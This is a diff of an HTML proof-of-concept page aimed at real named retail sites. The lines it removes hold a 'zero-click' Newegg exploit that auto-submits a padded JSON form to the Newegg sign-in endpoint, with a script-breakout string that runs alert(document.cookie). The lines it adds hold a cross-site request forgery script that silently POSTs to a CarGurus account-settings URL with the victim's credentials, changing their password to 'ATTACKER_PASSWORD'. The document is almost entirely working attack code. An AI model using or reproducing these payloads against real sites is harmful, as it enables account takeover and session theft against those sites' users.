@@ -1,32 +1,11 @@
 <!doctype html>
-<html lang="en">
-<head>
-<meta charset="utf-8">
-
-
-  
-<title>Newegg F-5 zero-click proof</title>
-</head>
-<body>
-<p>Submitting the padded Payload form to the Newegg sign-in host. On success the tab title becomes <code>zqX</code>.</p>
-<form id="f" method="POST" action="https://secure.newegg.com/login/appFaceIDLadingPage" enctype="application/x-www-form-urlencoded">
-  <input type="hidden" name="Payload" id="payload">
-</form>
 <script>
-  var injected = "</" + "script><script>window.zqX=1;alert(document.cookie);//";
-  var payload = JSON.stringify({
-    zqPad: new Array(140 * 1024 + 1).join("A"),
-    userState: JSON.stringify({ APPType: "android" }),
-    iOSFaceIdLoginInfo: {
-      isIOSFaceIdLoginSuccess: true,
-      Result: "Success",
-      LoginID: 1,
-      LoginToken: "zqTok",
-      LoginName: injected
-    }
-  });
-  document.getElementById("payload").value = payload;
-  document.getElementById("f").submit();
+const url = "https://www.cargurus.com/Cars/myAccount/accountSettings?type=userPassword&_data=.%2Froutes%2Faccount-settings%2Froute";
+fetch(url, {
+  method: "POST",
+  mode: "no-cors",
+  credentials: "include",
+  headers: {"Content-Type": "text/plain;charset=UTF-8"},
+  body: JSON.stringify({password: "ATTACKER_PASSWORD", oldPassword: null})
+});
 </script>
-</body>
-</html>
